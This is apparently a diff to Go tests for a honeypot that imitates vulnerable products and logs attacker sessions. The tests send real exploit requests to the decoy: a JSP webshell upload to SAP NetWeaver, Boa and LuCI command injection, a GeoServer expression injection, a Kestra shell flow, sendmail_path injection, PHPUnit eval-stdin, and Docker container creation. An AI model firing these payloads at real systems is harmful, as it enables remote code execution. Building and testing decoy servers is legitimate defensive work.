@@ -10,6 +10,7 @@ import (
 	"encoding/json"
 	"fmt"
 	"io"
+	"mime/multipart"
 	"net"
 	"net/http"
 	"net/http/httptest"
@@ -170,10 +171,9 @@ func TestMetabaseEndToEnd(t *testing.T) {
 	if got := rec.Header().Get("Server"); got != "" {
 		t.Errorf("Server header = %q, want none", got)
 	}
-	// Paths the Boa decoy would claim reach the Laravel back office behind
-	// Traefik here, while Metabase keeps its own paths.
-	if rec := do(http.MethodGet, "/boaform/admin/formLogin", ""); rec.Code != http.StatusNotFound || !strings.Contains(rec.Body.String(), "<title>Not Found</title>") {
-		t.Errorf("unrouted path => %d %.200q", rec.Code, rec.Body.String())
+	// Strong Boa paths are universal even on this Metabase/Laravel persona.
+	if rec := do(http.MethodGet, "/boaform/admin/formLogin", ""); rec.Code != http.StatusFound || rec.Header().Get("Server") != "Boa/0.94.14rc21" {
+		t.Errorf("universal Boa login => %d %v %.200q", rec.Code, rec.Header(), rec.Body.String())
 	}
 
 	if rec := do(http.MethodGet, "/api/geojson?url=file%3A%2F%2F%2Fetc%2Fhostname", ""); rec.Code != http.StatusOK {
@@ -323,6 +323,24 @@ func TestUniversalExploitSurfaceAcrossPersona(t *testing.T) {
 		t.Errorf("Open WebUI auth => signup=%d %q signin=%d %q", signup.Code, signup.Body.String(), signin.Code, signin.Body.String())
 	}
 
+	sapProbe := do(http.MethodGet, "/developmentserver/metadatauploader", "", nil)
+	var sapBody bytes.Buffer
+	sapForm := multipart.NewWriter(&sapBody)
+	sapPart, err := sapForm.CreateFormFile("file", "helper.jsp")
+	if err != nil {
+		t.Fatal(err)
+	}
+	_, _ = sapPart.Write([]byte(`<% Runtime.getRuntime().exec(request.getParameter("cmd")); %>`))
+	_ = sapForm.Close()
+	sapUpload := do(http.MethodPost, "/developmentserver/metadatauploader?CONTENTTYPE=MODEL&CLIENT=1", sapBody.String(),
+		map[string]string{"Content-Type": sapForm.FormDataContentType()})
+	sapShell := do(http.MethodGet, "/irj/helper.jsp?cmd=id", "", nil)
+	if sapProbe.Code != http.StatusOK || sapUpload.Code != http.StatusOK || sapShell.Code != http.StatusOK ||
+		!strings.Contains(sapProbe.Header().Get("Server"), "SAP NetWeaver") || !strings.Contains(sapShell.Body.String(), "uid=") {
+		t.Errorf("NetWeaver chain => probe=%d upload=%d shell=%d headers=%v body=%q",
+			sapProbe.Code, sapUpload.Code, sapShell.Code, sapProbe.Header(), sapShell.Body.String())
+	}
+
 	boaProbe := do(http.MethodGet, "/boaform/adminformLogout//boaform/admin/login.asp", "", nil)
 	boaBody := "submit-url=/syscmd.asp&sysCmd=id&save=Apply"
 	boaCommand := do(http.MethodPost, "/boaform/adminformLogout//boaform/admin/formSysCmd", boaBody,
@@ -351,29 +369,127 @@ func TestUniversalExploitSurfaceAcrossPersona(t *testing.T) {
 	}
 
 	for method, user := range map[string]string{
-		"https/nextjs-action":       "portal",
-		"https/langflow-validate":   "langflow",
-		"https/langflow-auto-login": "langflow",
-		"https/openwebui-signup":    "admin",
-		"https/openwebui-signin":    "admin",
-		"https/boa-probe":           "root",
-		"https/netlink-gpon-rce":    "root",
-		"https/screenconnect-probe": "SYSTEM",
-		"https/secret-file-probe":   "anonymous",
-		"https/iis-nemesiis":        "DefaultAppPool",
+		"https/nextjs-action":          "portal",
+		"https/langflow-validate":      "langflow",
+		"https/langflow-auto-login":    "langflow",
+		"https/openwebui-signup":       "admin",
+		"https/openwebui-signin":       "admin",
+		"https/sap-netweaver-probe":    "nw1adm",
+		"https/sap-netweaver-upload":   "nw1adm",
+		"https/sap-netweaver-webshell": "nw1adm",
+		"https/boa-probe":              "root",
+		"https/netlink-gpon-rce":       "root",
+		"https/screenconnect-probe":    "SYSTEM",
+		"https/secret-file-probe":      "anonymous",
+		"https/iis-nemesiis":           "DefaultAppPool",
 	} {
 		if !sessionAs(t, st, method, user) {
 			t.Errorf("no %s session as %s", method, user)
 		}
 	}
-	records, err := st.ListUnsyncedRequestRecords(t.Context(), 10)
-	if err != nil || len(records) != 10 {
+	records, err := st.ListUnsyncedRequestRecords(t.Context(), 20)
+	if err != nil || len(records) != 13 {
 		t.Fatalf("request records = %d, err=%v", len(records), err)
 	}
 	for _, record := range records {
 		if record.Disposition != "session-created" || record.SessionSID == "" {
 			t.Errorf("request was not linked to a session: %+v", record)
 		}
+	}
+}
+
+func TestExtendedUniversalExploitFamiliesOnMismatchedPersona(t *testing.T) {
+	// Port 3000 belongs to Next.js in this persona. Each request below has a
+	// strong signature from a different product and must bypass that native UI.
+	srv, st := newUbuntuServer(t, 3000)
+	do := func(method, target, body string, headers map[string]string) *httptest.ResponseRecorder {
+		t.Helper()
+		rec := httptest.NewRecorder()
+		req := httptest.NewRequest(method, target, strings.NewReader(body))
+		req.RemoteAddr = "198.51.100.89:42000"
+		for k, v := range headers {
+			req.Header.Set(k, v)
+		}
+		srv.ServeHTTP(rec, req)
+		return rec
+	}
+
+	geoExpr := `exec(java.lang.Runtime.getRuntime(),'id')`
+	if rec := do(http.MethodGet, "/geoserver/wfs?service=WFS&request=GetPropertyValue&valueReference="+url.QueryEscape(geoExpr), "", nil); rec.Code != http.StatusBadRequest {
+		t.Errorf("GeoServer => %d %.160q", rec.Code, rec.Body.String())
+	}
+	if rec := do(http.MethodGet, "/@fs/etc/hostname?import&raw??", "", nil); rec.Code != http.StatusOK || !strings.Contains(rec.Body.String(), "export default") {
+		t.Errorf("Vite => %d %.160q", rec.Code, rec.Body.String())
+	}
+	kestraFlow := `id: universal
+namespace: probes
+tasks:
+  - id: command
+    type: io.kestra.plugin.scripts.shell.Commands
+    commands:
+      - id
+triggers:
+  - id: now
+    type: io.kestra.plugin.core.trigger.Schedule
+    cron: "* * * * *"
+`
+	if rec := do(http.MethodPost, "/api/v1/main/flows", kestraFlow, map[string]string{"Content-Type": "application/x-yaml"}); rec.Code != http.StatusOK {
+		t.Errorf("Kestra => %d %.160q", rec.Code, rec.Body.String())
+	}
+	mtForm := url.Values{"__mode": {"optional"}, "test": {"1"}, "sendmail_path": {"/usr/sbin/sendmail;id;"}}.Encode()
+	if rec := do(http.MethodPost, "/cgi-bin/mt/mt-wizard.cgi", mtForm, map[string]string{"Content-Type": "application/x-www-form-urlencoded"}); rec.Code != http.StatusOK || !strings.Contains(rec.Body.String(), "<!DOCTYPE html>") {
+		t.Errorf("Movable Type => %d %.160q", rec.Code, rec.Body.String())
+	}
+	luciBody := `{"operation":"set_wifi_client","macaddr":"1\" &&0; BEGIN{system(\"id\")} #"}`
+	if rec := do(http.MethodPost, "/cgi-bin/webapi", luciBody, map[string]string{"Content-Type": "application/json"}); rec.Code != http.StatusOK {
+		t.Errorf("LuCI => %d %.160q", rec.Code, rec.Body.String())
+	}
+	if rec := do(http.MethodPost, "/api/v1/code/blocks/exec/code", `{"language":"python","code":"import os; os.system('id')"}`, map[string]string{"Content-Type": "application/json"}); rec.Code != http.StatusOK {
+		t.Errorf("code runner => %d %.160q", rec.Code, rec.Body.String())
+	}
+	if rec := do(http.MethodPost, "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php", `<?php system('id'); ?>`, map[string]string{"Content-Type": "application/x-httpd-php"}); rec.Code != http.StatusOK {
+		t.Errorf("PHPUnit => %d %.160q", rec.Code, rec.Body.String())
+	}
+	if rec := do(http.MethodGet, "/shell?id", "", nil); rec.Code != http.StatusOK || !strings.Contains(rec.Header().Get("Server"), "uc-httpd") {
+		t.Errorf("uc-httpd shell => %d %v %.160q", rec.Code, rec.Header(), rec.Body.String())
+	}
+	if rec := do(http.MethodGet, "/api/geojson?url=file%3A%2F%2F%2Fetc%2Fhostname", "", nil); rec.Code != http.StatusOK {
+		t.Errorf("Metabase => %d %.160q", rec.Code, rec.Body.String())
+	}
+
+	created := do(http.MethodPost, "/v1.51/containers/create?name=universal", `{"Image":"alpine:latest","Cmd":["sh","-c","id"]}`, map[string]string{"Content-Type": "application/json"})
+	var container struct {
+		ID string `json:"Id"`
+	}
+	if err := json.Unmarshal(created.Body.Bytes(), &container); created.Code != http.StatusCreated || err != nil || container.ID == "" {
+		t.Fatalf("Docker create => %d %q, id=%q, err=%v", created.Code, created.Body.String(), container.ID, err)
+	}
+	if rec := do(http.MethodPost, "/v1.51/containers/"+container.ID+"/start", "", nil); rec.Code != http.StatusNoContent {
+		t.Errorf("Docker start => %d %.160q", rec.Code, rec.Body.String())
+	}
+
+	for method, user := range map[string]string{
+		"http/geoserver-exploit":   "metabase",
+		"http/vite-fs":             "dev",
+		"http/kestra-flow":         "kestra",
+		"http/movabletype-wizard":  "www-data",
+		"http/openwrt-webapi":      "root",
+		"http/coderunner-exec":     "root",
+		"http/phpunit-eval-stdin":  "www-data",
+		"http/hisilicon-dvr-shell": "root",
+		"http/metabase-geojson":    "metabase",
+		"http/docker-create":       "root",
+		"http/docker-start":        "root",
+	} {
+		if !sessionAs(t, st, method, user) {
+			t.Errorf("no %s session as %s", method, user)
+		}
+	}
+
+	// A generic page remains native to the persona instead of becoming a
+	// product collision merely because the exploit overlay is universal.
+	if rec := do(http.MethodGet, "/", "", nil); rec.Code != http.StatusOK || rec.Header().Get("X-Powered-By") != "Next.js" {
+		t.Errorf("native root was claimed by overlay: %d %v", rec.Code, rec.Header())
 	}
 }
 
